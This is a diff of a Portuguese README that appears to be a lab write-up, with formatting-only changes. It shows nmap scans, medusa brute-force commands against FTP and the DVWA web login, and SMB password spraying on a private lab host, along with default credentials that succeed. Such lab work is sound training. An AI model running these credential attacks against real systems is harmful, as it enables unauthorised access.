@@ -29,6 +29,7 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
     nmap -sV -p 21,21,80,445,139 192.168.56.101
 
    -sV checa a versão dos serviços 
+   
    -p checa as portas
 
 
@@ -49,8 +50,11 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
     medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp -t 6
 
    -U - arquivo com a lista de usuários a testar
+   
    -P - arquivo com a lista de senhas a testar
+   
    -M ftp - define o serviço alvo como FTP
+   
    -t 6 - número de tentativas simultâneas (threads)
 
 
@@ -59,6 +63,7 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
     ftp 192.168.56.101
 
    user: msfadmin
+   
    pass: msfadmin
 
    login realizado com sucesso
@@ -69,8 +74,8 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
     192.168.56.101/dvwa/login.php
 
    na aba desenvolvedor checamos os parâmetros:
-   username
-   password
+   username,
+   password,
    Login
 
 ### Invadindo web com medusa
@@ -84,6 +89,7 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
 ### Acesso web
 
    username: admin
+   
    password: password
 
    login realizado com sucesso
@@ -115,6 +121,7 @@ e reconhecer vulnerabilidades comuns, como o uso de senhas fracas.
     medusa -h 192.168.56.101 -U smb_users.txt -P senhas_spray.txt -M smbnt -t 2 -T 50
 
    -M para indicar o ataque no smbnt
+   
    -T 50 para até 50 hosts paralelos
 
    Access Found
